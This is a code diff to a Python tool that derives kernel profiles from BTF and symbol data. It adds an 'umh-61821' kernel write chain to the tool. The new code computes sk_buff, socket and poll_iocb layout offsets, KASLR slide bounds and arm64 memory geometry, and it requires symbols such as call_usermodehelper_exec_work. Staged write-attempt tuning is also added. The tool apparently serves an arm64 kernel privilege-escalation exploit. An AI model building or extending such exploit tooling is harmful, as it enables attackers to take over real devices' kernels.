@@ -176,6 +176,12 @@ PROFILE_FIELDS = [
     ("sub_envp_off", False),
     ("sub_wait_off", False),
     ("completion_task_list_off", False),
+    ("fast_stage_a_map", False),
+    ("fast_stage_a_spec", False),
+    ("fast_stage_a_attempts", False),
+    ("fast_stage_b_spec", False),
+    ("fast_stage_c_spec", False),
+    ("fast_write_attempts", False),
 ]
 
 # 64-bit fields; every other numeric key is an unsigned int offset.
@@ -808,7 +814,20 @@ def build_profile(btf: Btf, syms: dict[str, int], *, series: str, label: str,
                   build: str, release: str | None = None,
                   embedded_release: str | None = None,
                   allow_mismatch: bool = False,
-                  verified: bool = False) -> tuple[dict, dict]:
+                  verified: bool = False,
+                  chain: str = "",
+                  slide_align: int | None = None,
+                  slide_min: int | None = None,
+                  slide_max: int | None = None,
+                  vmemmap_start: int = 0,
+                  vmemmap_end: int = 0,
+                  page_offset: int = 0,
+                  fast_stage_a_map: int = 0,
+                  fast_stage_a_spec: int = 0,
+                  fast_stage_a_attempts: int = 0,
+                  fast_stage_b_spec: int = 0,
+                  fast_stage_c_spec: int = 0,
+                  fast_write_attempts: int = 0) -> tuple[dict, dict]:
     """Assemble the flat profile dict plus a summary dict."""
     embedded = embedded_release
     if embedded is None:
@@ -834,6 +853,18 @@ def build_profile(btf: Btf, syms: dict[str, int], *, series: str, label: str,
         raise ProfileError("release string too long for profile (max 127)")
 
     offs = derive_offsets(btf)
+    offs["vmemmap_start"] = vmemmap_start
+    offs["vmemmap_end"] = vmemmap_end
+    offs["page_offset"] = page_offset
+    if chain == "umh-61821":
+        poll_wait = _req(btf, "poll_iocb", "wait")
+        poll_work = _req(btf, "poll_iocb", "work")
+        poll_sched = _req(btf, "poll_iocb", "work_scheduled")
+        if poll_work <= poll_wait or poll_wait <= poll_sched:
+            raise ProfileError("bad poll_iocb work/wait geometry")
+        offs["poll_work_delta"] = poll_work - poll_wait
+        offs["poll_work_sched_back"] = poll_wait - poll_sched
+        offs["leak_use_vmsplice"] = 1
     resolved = resolve_symbols(syms)
 
     profile: dict = {}
@@ -861,17 +892,31 @@ def build_profile(btf: Btf, syms: dict[str, int], *, series: str, label: str,
         elif key == "page_size":
             profile[key] = PAGE_SIZE
         elif key == "slide_align":
-            profile[key] = SLIDE_ALIGN
+            profile[key] = SLIDE_ALIGN if slide_align is None else slide_align
         elif key == "slide_min":
-            profile[key] = SLIDE_MIN
+            profile[key] = SLIDE_MIN if slide_min is None else slide_min
         elif key == "slide_max":
-            profile[key] = SLIDE_MAX
+            profile[key] = SLIDE_MAX if slide_max is None else slide_max
         elif key == "heap_va_min":
             profile[key] = HEAP_VA_MIN
         elif key == "heap_va_max":
             profile[key] = HEAP_VA_MAX
+        elif key == "fast_stage_a_map":
+            profile[key] = fast_stage_a_map
+        elif key == "fast_stage_a_spec":
+            profile[key] = fast_stage_a_spec
+        elif key == "fast_stage_a_attempts":
+            profile[key] = fast_stage_a_attempts
+        elif key == "fast_stage_b_spec":
+            profile[key] = fast_stage_b_spec
+        elif key == "fast_stage_c_spec":
+            profile[key] = fast_stage_c_spec
+        elif key == "fast_write_attempts":
+            profile[key] = fast_write_attempts
         else:
             raise ProfileError(f"internal: unhandled profile key {key}")
+    if chain:
+        profile["chain"] = chain
 
     validate_profile(profile)
 
@@ -985,6 +1030,79 @@ def validate_profile(profile: dict) -> None:
     chain = profile.get("chain", "")
     if chain and chain not in ("txopt-sock-ofree", "umh-61821"):
         raise ProfileError(f"unsupported profile chain: {chain}")
+    if chain == "umh-61821":
+        if vals["leak_use_vmsplice"] != 1:
+            raise ProfileError("umh-61821 requires leak_use_vmsplice=1")
+        sps = vals["struct_page_size"]
+        if sps < 32 or sps & (sps - 1):
+            raise ProfileError(f"bad struct_page_size {sps}")
+        if (vals["vmemmap_start"] >= vals["vmemmap_end"] or
+                vals["vmemmap_start"] & (page - 1) or
+                vals["vmemmap_end"] & (page - 1) or
+                vals["page_offset"] == 0 or
+                vals["page_offset"] & (page - 1)):
+            raise ProfileError("bad umh-61821 page geometry")
+        for key in (
+                "sym_user_page_pipe_buf_ops", "sym_sock_rmem_free",
+                "sym_sock_wfree", "sym_sock_def_wakeup",
+                "sym_aio_poll_wake",
+                "sym_call_usermodehelper_exec_work"):
+            if vals[key] == 0:
+                raise ProfileError(f"umh-61821 requires {key}")
+        fclone_span = (vals["fclones_ref_off"] -
+                       vals["fclones_skb2_off"])
+        if fclone_span <= 0:
+            raise ProfileError("bad umh-61821 fclone geometry")
+        for key, width in (
+                ("skb_sk_off", 8), ("skb_destructor_off", 8),
+                ("skb_fclone_byte_off", 1), ("skb_truesize_off", 4),
+                ("skb_users_off", 4), ("skb_refdst_off", 8),
+                ("skb_nfct_off", 8), ("skb_active_extensions_off", 1),
+                ("skb_head_off", 8)):
+            if vals[key] + width > fclone_span:
+                raise ProfileError(
+                    f"umh-61821 {key} exceeds fclone span")
+        for key, width in (
+                ("sk_rmem_alloc_off", 4), ("sk_wmem_alloc_off", 4),
+                ("sk_flags_off", 8), ("sk_wq_off", 8),
+                ("sk_write_space_off", 8)):
+            if vals[key] + width > page:
+                raise ProfileError(f"umh-61821 {key} exceeds page size")
+        if (vals["poll_work_sched_back"] == 0 or
+                vals["poll_work_sched_back"] >= page or
+                vals["poll_work_delta"] == 0 or
+                vals["wait_func_off"] + 8 >
+                    vals["wait_entry_off"] or
+                vals["wait_entry_off"] + 16 >
+                    vals["poll_work_delta"] or
+                vals["poll_work_delta"] + vals["sub_wait_off"] + 8 >
+                    page or
+                vals["work_func_off"] + 8 >
+                    vals["sub_complete_off"] or
+                vals["sub_complete_off"] + 8 >
+                    vals["sub_wait_off"] or
+                vals["sub_wait_off"] + 8 > page or
+                vals["completion_task_list_off"] + 16 > page or
+                vals["socket_wq_head_off"] + 16 > page):
+            raise ProfileError("bad umh-61821 layout offsets")
+    if any(vals[key] for key in (
+            "fast_stage_a_map", "fast_stage_a_spec",
+            "fast_stage_a_attempts")):
+        if (chain != "umh-61821" or
+                vals["fast_stage_a_attempts"] == 0 or
+                vals["fast_stage_a_attempts"] > 32 or
+                vals["fast_stage_a_map"] > 7 or
+                vals["fast_stage_a_spec"] > 1):
+            raise ProfileError("bad fast Stage A tuning")
+    if any(vals[key] for key in (
+            "fast_stage_b_spec", "fast_stage_c_spec",
+            "fast_write_attempts")):
+        if (chain != "umh-61821" or
+                vals["fast_write_attempts"] == 0 or
+                vals["fast_write_attempts"] > 32 or
+                vals["fast_stage_b_spec"] >= 2 or
+                vals["fast_stage_c_spec"] >= 1):
+            raise ProfileError("bad fast write tuning")
 
 
 def dump_profile(profile: dict) -> str:
@@ -1079,7 +1197,20 @@ def build_profile_from_files(kernel_path: str | Path,
                              label: str, build: str,
                              release: str | None = None,
                              allow_mismatch: bool = False,
-                             verified: bool = False) -> tuple[dict, dict, dict]:
+                             verified: bool = False,
+                             chain: str = "",
+                             slide_align: int | None = None,
+                             slide_min: int | None = None,
+                             slide_max: int | None = None,
+                             vmemmap_start: int = 0,
+                             vmemmap_end: int = 0,
+                             page_offset: int = 0,
+                             fast_stage_a_map: int = 0,
+                             fast_stage_a_spec: int = 0,
+                             fast_stage_a_attempts: int = 0,
+                             fast_stage_b_spec: int = 0,
+                             fast_stage_c_spec: int = 0,
+                             fast_write_attempts: int = 0) -> tuple[dict, dict, dict]:
     kernel, meta = load_kernel(kernel_path)
     embedded = extract_release(kernel)
     btf = load_btf(kernel)
@@ -1088,7 +1219,15 @@ def build_profile_from_files(kernel_path: str | Path,
     profile, summary = build_profile(
         btf, syms, series=series, label=label, build=build,
         release=release, embedded_release=embedded,
-        allow_mismatch=allow_mismatch, verified=verified)
+        allow_mismatch=allow_mismatch, verified=verified, chain=chain,
+        slide_align=slide_align, slide_min=slide_min, slide_max=slide_max,
+        vmemmap_start=vmemmap_start, vmemmap_end=vmemmap_end,
+        page_offset=page_offset, fast_stage_a_map=fast_stage_a_map,
+        fast_stage_a_spec=fast_stage_a_spec,
+        fast_stage_a_attempts=fast_stage_a_attempts,
+        fast_stage_b_spec=fast_stage_b_spec,
+        fast_stage_c_spec=fast_stage_c_spec,
+        fast_write_attempts=fast_write_attempts)
     return profile, summary, meta
 
 
@@ -1109,6 +1248,35 @@ def main(argv: list[str] | None = None) -> int:
                     help="allow --release to differ from the embedded version")
     ap.add_argument("--verified", action="store_true",
                     help="mark verified=1 (only with real device evidence)")
+    ap.add_argument("--chain", default="",
+                    choices=("", "txopt-sock-ofree", "umh-61821"),
+                    help="kernel write chain (default: legacy empty chain)")
+    ap.add_argument("--slide-align", type=lambda v: int(v, 0), default=None,
+                    help="KASLR slide alignment (default: legacy constant)")
+    ap.add_argument("--slide-min", type=lambda v: int(v, 0), default=None,
+                    help="minimum KASLR slide (default: legacy constant)")
+    ap.add_argument("--slide-max", type=lambda v: int(v, 0), default=None,
+                    help="exclusive maximum KASLR slide")
+    ap.add_argument("--vmemmap-start", type=lambda v: int(v, 0), default=0,
+                    help="arm64 vmemmap start (required for umh-61821)")
+    ap.add_argument("--vmemmap-end", type=lambda v: int(v, 0), default=0,
+                    help="arm64 vmemmap end (required for umh-61821)")
+    ap.add_argument("--page-offset", type=lambda v: int(v, 0), default=0,
+                    help="arm64 direct-map page_offset (required for umh-61821)")
+    ap.add_argument("--fast-stage-a-map", type=lambda v: int(v, 0), default=0,
+                    help="priority Stage A CPU-map index (0..7)")
+    ap.add_argument("--fast-stage-a-spec", type=lambda v: int(v, 0), default=0,
+                    help="priority Stage A timing-spec start index (0..1)")
+    ap.add_argument("--fast-stage-a-attempts", type=lambda v: int(v, 0),
+                    default=0,
+                    help="priority Stage A attempts before the full sweep (0 disables)")
+    ap.add_argument("--fast-stage-b-spec", type=lambda v: int(v, 0),
+                    default=0, help="priority Stage B write-spec start index")
+    ap.add_argument("--fast-stage-c-spec", type=lambda v: int(v, 0),
+                    default=0, help="priority Stage C write-spec start index")
+    ap.add_argument("--fast-write-attempts", type=lambda v: int(v, 0),
+                    default=0,
+                    help="priority Stage B/C attempts before their full sweep (0 disables)")
     ap.add_argument("--out", default=None, help="write profile JSON to PATH")
     args = ap.parse_args(argv)
 
@@ -1123,7 +1291,16 @@ def main(argv: list[str] | None = None) -> int:
             btf, syms, series=args.series, label=args.label,
             build=args.build, release=args.release,
             embedded_release=embedded, allow_mismatch=args.allow_mismatch,
-            verified=args.verified)
+            verified=args.verified, chain=args.chain,
+            slide_align=args.slide_align, slide_min=args.slide_min,
+            slide_max=args.slide_max, vmemmap_start=args.vmemmap_start,
+            vmemmap_end=args.vmemmap_end, page_offset=args.page_offset,
+            fast_stage_a_map=args.fast_stage_a_map,
+            fast_stage_a_spec=args.fast_stage_a_spec,
+            fast_stage_a_attempts=args.fast_stage_a_attempts,
+            fast_stage_b_spec=args.fast_stage_b_spec,
+            fast_stage_c_spec=args.fast_stage_c_spec,
+            fast_write_attempts=args.fast_write_attempts)
         text = dump_profile(profile)
         # Round-trip through JSON to guarantee the emitted file parses back.
         parsed = json.loads(text)
